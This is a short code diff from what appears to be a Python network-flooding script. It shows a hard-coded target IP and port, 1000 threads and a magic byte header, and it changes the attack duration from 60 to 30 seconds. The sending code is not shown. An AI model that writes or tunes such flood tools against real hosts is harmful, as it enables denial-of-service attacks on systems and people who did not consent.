@@ -2,7 +2,7 @@ import socket, random, threading, time, struct
 
 TARGET   = "34.0.3.8"
 PORT     = 23223
-DURATION = 60
+DURATION = 30
 THREADS  = 1000
 
 MAGIC = bytes.fromhex("452ab70f")
